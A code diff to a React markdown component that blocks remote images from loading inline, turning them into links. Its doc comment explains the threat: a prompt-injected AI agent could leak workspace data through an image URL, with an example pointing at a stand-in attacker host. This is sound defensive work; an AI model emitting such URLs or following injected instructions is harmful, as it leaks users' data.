@@ -14,6 +14,22 @@ import ReactMarkdown, {
 import remarkGfm from 'remark-gfm';
 import { CodeBlock } from './code-block';
 
+/**
+ * Whether an image may load without a click: only from this origin. Markdown
+ * here renders AI agent replies and scan-derived text, so a remote image
+ * would be fetched as soon as it renders, and a prompt-injected agent could
+ * put workspace data in its URL (`![](https://attacker/?d=...)`).
+ */
+export function isInlineImageSrc(src: unknown): src is string {
+  if (typeof src !== 'string' || src.trim() === '') return false;
+  try {
+    const url = new URL(src, window.location.href);
+    return url.origin === window.location.origin;
+  } catch {
+    return false;
+  }
+}
+
 interface MarkdownProps {
   content: string;
   className?: string;
@@ -45,6 +61,33 @@ const heading = 'font-semibold tracking-tight leading-snug first:mt-0';
 
 const linkClass =
   'font-medium text-primary underline decoration-primary/30 underline-offset-[3px] transition-colors wrap-anywhere hover:decoration-primary';
+
+const MarkdownImage = ({
+  node: _node,
+  className,
+  src,
+  alt,
+  ...props
+}: ComponentPropsWithoutRef<'img'> & ExtraProps) => {
+  if (isInlineImageSrc(src)) {
+    return (
+      <img
+        className={cn('my-2 max-w-full rounded-md border', className)}
+        src={src}
+        alt={alt}
+        {...props}
+      />
+    );
+  }
+  // A remote image becomes a link: nothing is fetched until the user opens it.
+  return typeof src === 'string' && src !== '' ? (
+    <OpenLink className={linkClass} href={src} target="_blank" rel="noopener noreferrer">
+      {alt || src}
+    </OpenLink>
+  ) : (
+    <>{alt}</>
+  );
+};
 const Th = withClass('th', 'px-3 py-2 text-left align-middle font-semibold');
 const Td = withClass('td', 'px-3 py-2 align-top');
 
@@ -87,7 +130,7 @@ const fullComponents: Components = {
       {...props}
     />
   ),
-  img: withClass('img', 'my-2 max-w-full rounded-md border'),
+  img: MarkdownImage,
   table: ({ node: _node, className, ...props }) => (
     <div className={cn(block, 'w-full overflow-x-auto rounded-lg border')}>
       <table
